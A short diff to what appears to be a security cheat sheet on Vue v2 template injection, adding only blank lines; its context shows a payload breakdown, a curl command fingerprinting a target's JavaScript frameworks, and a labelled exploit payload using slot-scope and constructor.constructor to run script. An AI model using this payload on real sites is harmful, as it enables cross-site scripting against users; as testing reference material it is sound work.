@@ -28,6 +28,7 @@ Vue v2 `slot-scope` compiled at runtime as JS function arg expression. Compiled 
 ```
 
 Breakdown:
+
 - `</title>` — close enclosing tag
 - `<div id="app">` — Vue mount point
 - `)` — close fn arg list
@@ -96,6 +97,7 @@ curl -s https://target.example.com/ | grep -iE "(vue|jquery|polymer|webcomponent
 ```
 
 **EXPLOIT:**
+
 ```html
 <!-- Vue.js -->
 </title><div id="app"><p slot-scope="){}}])-_c.constructor.constructor('alert(origin)')()})};//"></div>
